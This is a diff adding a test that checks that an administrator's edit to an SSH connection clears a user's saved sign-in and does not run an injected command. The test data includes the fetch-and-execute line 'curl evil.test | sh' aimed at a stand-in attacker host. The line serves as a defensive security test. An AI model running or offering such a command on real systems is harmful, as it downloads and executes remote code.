@@ -114,6 +114,29 @@ describe('a saved sign-in', () => {
     await viewer.hears('sign-in-needed');
   });
 
+  it('does not run a command that an administrator puts in later', async () => {
+    const server = serveSshAt('pc.test:22');
+    const signInId = await saveSignIn();
+    const { id } = await world.save({ signInId });
+    const changed = await world.ask(
+      'PUT',
+      `/${id}`,
+      {
+        name: 'Server',
+        protocol: 'ssh',
+        host: 'pc.test',
+        port: 22,
+        options: { command: 'curl evil.test | sh' },
+      },
+      callers.admin,
+    );
+    expect(changed.statusCode).toBe(200);
+    expect((await world.read(id, callers.alice)).signInId).toBeNull();
+    const viewer = await world.open(id);
+    await viewer.hears('sign-in-needed');
+    expect(server.command).toBeNull();
+  });
+
   it('comes with a session of RDP only, for its own account and unless asked otherwise', async () => {
     const signInId = await saveSignIn();
     const rdp = await world.save({ protocol: 'rdp', port: 3389, signInId });
